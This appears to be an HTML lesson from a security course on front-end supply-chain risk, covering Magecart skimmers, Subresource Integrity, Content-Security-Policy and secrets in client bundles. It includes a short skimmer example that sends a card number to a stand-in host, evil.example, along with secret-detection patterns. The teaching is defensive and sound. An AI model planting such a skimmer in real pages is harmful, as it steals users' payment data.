@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Front-End Supply Chain &amp; Client-Side Risk — Sentinel</title>
+  <meta name="description" content="Everything you ship to the browser is attackable and often third-party; how SRI, CSP, and secret hygiene defend the client." />
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%2322d3ee' d='M12 2 4 5v6c0 5 3.4 8.5 8 11 4.6-2.5 8-6 8-11V5z'/%3E%3C/svg%3E" />
+  <link rel="stylesheet" href="../assets/theme.css" />
+</head>
+<body data-page="lesson" data-lesson="frontend-supply-chain">
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header id="appbar"></header>
+
+  <div class="layout">
+    <aside id="sidebar" class="sidebar" aria-label="Course navigation"></aside>
+
+    <main id="main" class="doc">
+      <nav id="breadcrumb" aria-label="Breadcrumb"></nav>
+      <div class="doc-head">
+        <h1>Front-End Supply Chain &amp; Client-Side Risk</h1>
+        <div id="lesson-meta"></div>
+      </div>
+
+      <article class="prose">
+        <section id="tldr">
+          <p class="lead"><strong>Every byte you send to the browser runs on someone else's machine, with your users' session, and much of it is code you did not write.</strong> A single third-party script — an analytics tag, a chat widget, a payment SDK — executes with the exact same authority as your own code: it can read the DOM, steal form fields, and call your APIs as the logged-in user. When an attacker compromises that script's source (the CDN, the vendor, the package), your site ships their payload to every visitor. The defenses are pinning what you load, constraining what can run, and never trusting the client with a secret.</p>
+        </section>
+
+        <section id="how-it-works">
+          <h2>How it works</h2>
+          <p>A web page is not one program. It is a bag of scripts, each of which the browser grants <em>full, equal</em> access to the page: the DOM, cookies (unless <code>HttpOnly</code>), <code>localStorage</code>, the network via <code>fetch</code>, and every keystroke in every form. There is no privilege separation between "your" JavaScript and "their" JavaScript. When you write <code>&lt;script src="https://cdn.example.com/widget.js"&gt;</code>, you are saying: <em>let whatever bytes that URL returns, right now, do anything on this page.</em></p>
+          <p>That is a <strong>trust boundary</strong> you crossed without noticing. The boundary is not the network edge; it is the moment a byte from a third party becomes an instruction in your users' browsers. See <a href="trust-boundaries.html">Trust Boundaries</a>.</p>
+          <p>The attacker does not need to breach <em>you</em>. They need to change what that URL returns. Any of these does it:</p>
+          <ul>
+            <li>Compromise the CDN or the vendor's build pipeline, so the same URL now serves extra code.</li>
+            <li>Publish a malicious version of an npm package your bundle pulls in (typosquat, or a hijacked maintainer account). See <a href="typosquatting.html">Typosquatting</a>.</li>
+            <li>Take over an expired domain or an S3 bucket a script tag still points at.</li>
+          </ul>
+          <p>This class of attack has a name in the payments world — <strong>Magecart</strong> — because the classic payload is a "digital skimmer": a few lines injected into a checkout page that copy card numbers out of the form as the victim types and beacon them to the attacker.</p>
+          <div class="code" data-lang="javascript">
+            <div class="code-bar"><span class="lang">javascript</span></div>
+            <pre><code>// A real skimmer is this small. It runs because it is "just another script".
+document.querySelector('#pay-form').addEventListener('submit', () =&gt; {
+  const card = document.querySelector('#cc-number').value;
+  navigator.sendBeacon('https://evil.example/collect', card); // exfiltrate
+});</code></pre>
+          </div>
+          <p>Nothing here is exotic. It is ordinary DOM code — which is exactly why it is invisible unless you constrain what scripts are allowed to load and where they are allowed to send data.</p>
+          <div class="callout note">
+            <div class="callout-title">The source is the whole site, not the request</div>
+            With injection, one request carries the attack. Here, the "source" is <em>every asset your page composes at load time</em>. A review that only reads your first-party code misses the largest attack surface: the code that arrives from elsewhere at runtime.
+          </div>
+        </section>
+
+        <section id="lab">
+          <h2>In code: vulnerable → fixed</h2>
+          <p>The tells live in your HTML templates, your bundler config, and your client-side JavaScript. Train your eye on scripts loaded from a URL you don't control, and secrets that reach the browser.</p>
+
+          <h3>1. Third-party script with no integrity check</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">checkout.html</span><span class="lang">html</span></div>
+              <pre><code>&lt;!-- whatever this URL returns runs with full page authority --&gt;
+&lt;script src="https://cdn.vendor.io/widget/v3/pay.js"&gt;&lt;/script&gt;</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">checkout.html</span><span class="lang">html</span></div>
+              <pre><code>&lt;!-- browser refuses to run it unless the bytes hash to this digest --&gt;
+&lt;script src="https://cdn.vendor.io/widget/v3/pay.js"
+        integrity="sha384-oqVuAfXRKap7fdgcCY5uykM6+R9GqQ8K/uxy9rx7HNQlGYl1kPzQho1wx4JwY8w"
+        crossorigin="anonymous"&gt;&lt;/script&gt;</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a <code>&lt;script src="https://…"&gt;</code> pointing off your origin with <em>no</em> <code>integrity=</code> attribute. Subresource Integrity (SRI) makes the browser hash the fetched bytes and refuse to execute if they don't match the pin. If the CDN swaps the file, the page fails closed instead of running the attacker's code. Note: SRI only fits assets with a <em>stable</em> URL — it cannot pin a script that legitimately changes on every load (see the fixing section).</div>
+
+          <h3>2. A secret shipped to the browser</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">config.js</span><span class="lang">javascript</span></div>
+              <pre><code>// bundled into the client JS — visible to anyone who opens devtools
+const STRIPE_SECRET = "sk_live_51H8xR2eZv...";     // server key in the browser
+const client = new PaymentClient({ apiKey: STRIPE_SECRET });</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">config.js + api/charge.js</span><span class="lang">javascript</span></div>
+              <pre><code>// client holds only a publishable/anon key with no privileged scope
+const client = new PaymentClient({ apiKey: "pk_live_51H8xR2..." });
+// the secret key lives server-side; the browser calls YOUR endpoint,
+// which authenticates the user, then talks to Stripe with sk_live_*.</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> any <code>secret</code>, <code>private</code>, <code>sk_</code>, <code>_KEY</code>, or bearer token in code that gets bundled for the browser (anything imported into your front-end entrypoint, or a <code>NEXT_PUBLIC_*</code> / <code>VITE_*</code> / <code>REACT_APP_*</code> env var). <strong>Shipping to the client is publishing.</strong> Minification is not secrecy — devtools shows every string. Move the secret behind a server endpoint and give the browser only a public, scoped credential. See <a href="secrets-exposure.html">Secrets Exposure</a>.</div>
+
+          <h3>3. Loading the whole DOM into an unbounded third party</h3>
+          <div class="lab">
+            <div class="code lab-bad">
+              <div class="code-bar"><span class="lab-label">✗ Vulnerable</span><span class="file">index.html</span><span class="lang">html</span></div>
+              <pre><code>&lt;!-- tag manager can inject arbitrary scripts later, no restrictions --&gt;
+&lt;script&gt;(function(w,d,s,l,i){/* GTM loader */})
+  (window,document,'script','dataLayer','GTM-XXXX');&lt;/script&gt;
+&lt;!-- no Content-Security-Policy header anywhere --&gt;</code></pre>
+            </div>
+            <div class="code lab-good">
+              <div class="code-bar"><span class="lab-label">✓ Fixed</span><span class="file">response headers</span><span class="lang">http</span></div>
+              <pre><code>Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' https://cdn.vendor.io https://www.googletagmanager.com;
+  connect-src 'self' https://api.mysite.com;
+  object-src 'none'; base-uri 'self'</code></pre>
+            </div>
+          </div>
+          <div class="tell"><b>The tell:</b> a page that loads a tag manager, A/B tester, or ad script but ships no <code>Content-Security-Policy</code> response header. CSP is an allow-list the browser enforces: <code>script-src</code> limits <em>where code may load from</em>, and <code>connect-src</code> limits <em>where it may send data</em> — so even an injected skimmer cannot beacon to <code>evil.example</code>. Grep the actual HTTP response, not the HTML; CSP lives in headers (or a <code>&lt;meta http-equiv&gt;</code>). See <a href="clickjacking-csp.html">Clickjacking &amp; CSP</a>.</div>
+        </section>
+
+        <section id="finding">
+          <h2>Finding it in a source review</h2>
+          <p>Front-end supply-chain review has three questions: <em>What third-party code loads? Is any of it pinned? Can any secret reach the browser?</em> Inventory first, then judge each hit.</p>
+
+          <h4>1. Inventory external scripts and client secrets</h4>
+          <div class="code" data-lang="bash">
+            <div class="code-bar"><span class="lang">bash</span></div>
+            <pre><code># external script/style tags — then check each for an integrity= attribute
+rg -n "&lt;script[^&gt;]*src=[\"']https?://" --type html
+rg -n "&lt;link[^&gt;]*rel=[\"']stylesheet[\"'][^&gt;]*href=[\"']https?://" --type html
+
+# secrets that may be bundled into the client (public-env prefixes + key shapes)
+rg -n "NEXT_PUBLIC_|VITE_|REACT_APP_|PUBLIC_|sk_live_|sk_test_|-----BEGIN|AKIA[0-9A-Z]{16}" \
+  --type-add 'front:*.{js,ts,jsx,tsx,vue,svelte,html,env}' -tfront</code></pre>
+          </div>
+
+          <h4>2. Flag the dangerous shapes</h4>
+          <div class="table-wrap">
+            <table>
+              <thead><tr><th>Shape</th><th>Example</th><th>Verdict</th></tr></thead>
+              <tbody>
+                <tr><td>External script, no SRI</td><td><code>&lt;script src="//cdn…"&gt;</code></td><td class="diff-advanced">Fix — add integrity or self-host</td></tr>
+                <tr><td>SRI present + <code>crossorigin</code></td><td><code>integrity="sha384-…"</code></td><td class="diff-intro">Good</td></tr>
+                <tr><td>Secret in client bundle</td><td><code>sk_live_…</code>, private key</td><td class="diff-advanced">Rotate now — it is public</td></tr>
+                <tr><td>No CSP response header</td><td>tag manager, ads, widgets</td><td class="diff-core">Add a script-src / connect-src allow-list</td></tr>
+                <tr><td>Version range on a browser dep</td><td><code>"widget": "^3.0.0"</code></td><td class="diff-core">Pin exact + lockfile; review updates</td></tr>
+              </tbody>
+            </table>
+          </div>
+
+          <h4>3. Encode it as a Semgrep rule</h4>
+          <p>Turn "external script without integrity" into a rule that fires on every PR:</p>
+          <div class="code" data-lang="yaml">
+            <div class="code-bar"><span class="file">sri-missing.yml</span><span class="lang">yaml</span></div>
+            <pre><code>rules:
+  - id: external-script-without-sri
+    languages: [html]
+    severity: WARNING
+    message: &gt;
+      External &lt;script&gt; loaded without a Subresource Integrity hash.
+      Add integrity="sha384-..." + crossorigin, or self-host the asset.
+    patterns:
+      - pattern-regex: &lt;script[^&gt;]*\bsrc=["']https?://[^"']+["'][^&gt;]*&gt;
+      - pattern-not-regex: &lt;script[^&gt;]*\bintegrity=["']sha(256|384|512)-</code></pre>
+          </div>
+          <p>For the dependency side, run a composition scanner over the lockfile so a known-bad or typosquatted browser package is caught before it ships: <code>osv-scanner --lockfile=package-lock.json</code>. See <a href="sca.html">Software Composition Analysis</a>.</p>
+        </section>
+
+        <section id="fixing">
+          <h2>Fixing it</h2>
+          <ul>
+            <li><strong>Pin with SRI, or self-host.</strong> For any third-party asset at a stable URL, add an <code>integrity</code> hash so a swapped file fails closed. If SRI does not fit (the vendor rotates the file), <em>self-host a reviewed, version-pinned copy</em> and update it deliberately — pull it into your own build and lockfile rather than hot-linking their CDN.</li>
+            <li><strong>Deploy a CSP as a runtime backstop.</strong> A strict <code>script-src</code> allow-list stops unexpected origins from loading code; <code>connect-src</code> stops a skimmer from exfiltrating even if it does run. Add <code>object-src 'none'</code> and <code>base-uri 'self'</code>. Prefer nonces/hashes over <code>'unsafe-inline'</code>. Roll it out with <code>Content-Security-Policy-Report-Only</code> first to find breakage. This is the same header that mitigates <a href="xss.html">XSS</a> — one control, two threats.</li>
+            <li><strong>Keep secrets server-side.</strong> The browser gets only public, narrowly-scoped credentials. Any privileged operation goes through your own endpoint that authenticates the user and holds the real key. Treat client env vars with public prefixes as published. See <a href="key-management.html">Key Management</a>.</li>
+            <li><strong>Control what enters the bundle.</strong> Pin exact versions with a lockfile and integrity hashes, minimize the number of third-party tags, and review every dependency bump — a front-end dep runs in your users' browsers, so it deserves the same scrutiny as server code. See <a href="typosquatting.html">Typosquatting</a> and <a href="sca.html">SCA</a>.</li>
+          </ul>
+          <div class="callout danger">
+            <div class="callout-title">Broken "fix": SRI on a versionless "latest" URL</div>
+            Adding <code>integrity</code> to a script whose URL intentionally serves changing content — <code>cdn.vendor.io/widget/latest.js</code> or an auto-updating loader — <em>breaks the page every time the vendor ships</em>, so teams delete the hash and are back to zero. SRI only works on immutable, versioned URLs. If the asset must auto-update, you cannot pin it by hash; self-host a pinned copy or wall it off with CSP instead. And note SRI protects <em>integrity, not confidentiality</em> — it stops a modified file from running, but a still-trusted script with SRI can still read the DOM.
+          </div>
+          <div class="callout warn">
+            <div class="callout-title">CSP is not a one-liner</div>
+            A CSP with <code>script-src 'unsafe-inline' 'unsafe-eval' *</code> is decorative — it allows everything. The value is in the restriction. Enumerate your real origins, use nonces for inline scripts, and tighten <code>connect-src</code> so exfiltration destinations are blocked too.
+          </div>
+        </section>
+
+        <section id="real-world">
+          <h2>Real-world</h2>
+          <p>This maps to <a href="https://cwe.mitre.org/data/definitions/829.html" target="_blank" rel="noopener">CWE-829: Inclusion of Functionality from an Untrusted Control Sphere</a>, and sits under OWASP's <strong>A08:2021 – Software and Data Integrity Failures</strong>, the category created specifically for supply-chain and unverified-update risk. Client-side JavaScript from a third party is untrusted functionality included at the highest privilege the page has.</p>
+          <ul>
+            <li><strong>British Airways (2018).</strong> Attackers modified a JavaScript file loaded by BA's payment pages and skimmed the card details of roughly 380,000 customers as they were typed — the archetypal Magecart attack. It drew one of the largest data-protection fines of its era. The injected code was a handful of lines, exactly like the skimmer above.</li>
+            <li><strong>Polyfill.io (2024).</strong> A widely-embedded polyfill CDN — used by well over 100,000 sites via a <code>&lt;script&gt;</code> tag — changed ownership and began serving malicious code to some visitors. Sites that hot-linked the CDN with no SRI had no defense; the same URL simply started returning attacker JavaScript. Sites that self-hosted or pinned were unaffected.</li>
+            <li><strong>The pattern, not the incident, is the lesson.</strong> Magecart-style skimming is not a single bug; it is a technique that recurs because embedding third-party JavaScript is the default and pinning it is opt-in. Any page that composes unpinned third-party code at load time is one vendor compromise away from shipping a skimmer.</li>
+          </ul>
+        </section>
+
+        <section id="quiz">
+          <h2>Self-check</h2>
+          <details class="quiz">
+            <summary>A teammate says "our checkout only loads scripts from HTTPS CDNs, so third-party code can't be tampered with." What's wrong with that reasoning?</summary>
+            <div class="answer">HTTPS protects the bytes <em>in transit</em> — it guarantees you received exactly what the CDN sent. It says nothing about whether the CDN (or the vendor's build, or a hijacked package) sent malicious bytes in the first place. If the source is compromised, HTTPS faithfully delivers the attacker's code. Integrity of the <em>content</em> needs SRI (a hash pin) or self-hosting a reviewed copy; confining what it can do needs CSP.</div>
+          </details>
+          <details class="quiz">
+            <summary>You find a Stripe secret key in the client bundle, but it's minified and "no one can find it." Is that a real problem?</summary>
+            <div class="answer">Yes, and it must be rotated immediately. Minification is not encryption — anyone can open devtools, view the network response, and read every string literal. Anything shipped to the browser is public. The fix is to keep the secret server-side and expose only a publishable/scoped key to the client, with privileged actions proxied through your own authenticated endpoint.</div>
+          </details>
+          <details class="quiz">
+            <summary>Your CSP allows loading scripts only from your own origin, yet an injected skimmer still runs. How, and what second CSP directive would have limited the damage?</summary>
+            <div class="answer">If the attacker got code onto your own origin (a compromised first-party bundle, or an <code>'unsafe-inline'</code> allowance), <code>script-src 'self'</code> happily runs it. Defense in depth: a tight <code>connect-src</code> (and <code>form-action</code>) limits where any running script can send data, so even an executing skimmer cannot beacon card numbers to <code>evil.example</code>. CSP is layered — restrict both what loads and where it can talk.</div>
+          </details>
+        </section>
+
+        <section id="checklist">
+          <h2>Review checklist</h2>
+          <ul class="checklist interactive" data-checklist>
+            <li><span>Every <code>&lt;script&gt;</code>/<code>&lt;link&gt;</code> loaded from a URL you don't control has an <code>integrity=</code> (SRI) hash, or is self-hosted from a version-pinned, reviewed copy.</span></li>
+            <li><span>SRI hashes are only used on immutable, versioned URLs — never on <code>latest</code>/auto-updating assets that would fail closed on every vendor release.</span></li>
+            <li><span>The page ships a <code>Content-Security-Policy</code> response header with a real <code>script-src</code> allow-list (no bare <code>*</code>, no needless <code>'unsafe-inline'</code>/<code>'unsafe-eval'</code>).</span></li>
+            <li><span>CSP also constrains <code>connect-src</code> (and <code>object-src 'none'</code>, <code>base-uri 'self'</code>) so a running script cannot freely exfiltrate.</span></li>
+            <li><span>No secret, private key, or privileged API token is present in any code bundled for the browser (checked public-env prefixes like <code>NEXT_PUBLIC_</code>/<code>VITE_</code>/<code>REACT_APP_</code>).</span></li>
+            <li><span>Front-end dependencies are pinned to exact versions with a lockfile + integrity hashes, and dependency bumps get reviewed.</span></li>
+            <li><span>The count of third-party tags (analytics, chat, ads, tag managers) is minimized and each one is justified.</span></li>
+          </ul>
+        </section>
+
+        <section id="takeaways">
+          <h2>Key takeaways</h2>
+          <ul>
+            <li>Every third-party script runs with your page's <strong>full authority</strong> — DOM, session, network — so its source is part of your attack surface.</li>
+            <li>The attacker changes what a URL <em>returns</em>; HTTPS doesn't help, because it faithfully delivers the tampered bytes. Pin content with <strong>SRI</strong> or self-host a reviewed copy.</li>
+            <li>Deploy a strict <strong>CSP</strong> as a backstop: <code>script-src</code> limits what loads, <code>connect-src</code> limits where a skimmer can exfiltrate.</li>
+            <li>The client can keep <strong>no secrets</strong> — shipping to the browser is publishing. Privileged keys stay server-side; the browser gets scoped public credentials.</li>
+            <li>Treat browser dependencies with the same rigor as server code: pin, lock, and review every bump.</li>
+          </ul>
+          <p class="dim">Further reading: <a href="https://cwe.mitre.org/data/definitions/829.html" target="_blank" rel="noopener">CWE-829</a> · <a href="https://owasp.org/Top10/A08_2021-Software_and_Data_Integrity_Failures/" target="_blank" rel="noopener">OWASP A08:2021</a> · <a href="https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity" target="_blank" rel="noopener">MDN: Subresource Integrity</a> · <a href="https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html" target="_blank" rel="noopener">OWASP CSP Cheat Sheet</a></p>
+        </section>
+      </article>
+
+      <div id="complete-bar"></div>
+      <div id="pager"></div>
+      <div id="related"></div>
+    </main>
+
+    <nav id="toc" class="toc" aria-label="On this page"></nav>
+  </div>
+
+  <script src="../assets/curriculum.js"></script>
+  <script src="../assets/search-index.js" onerror="this.dataset.missing=1"></script>
+  <script src="../assets/app.js"></script>
+</body>
+</html>
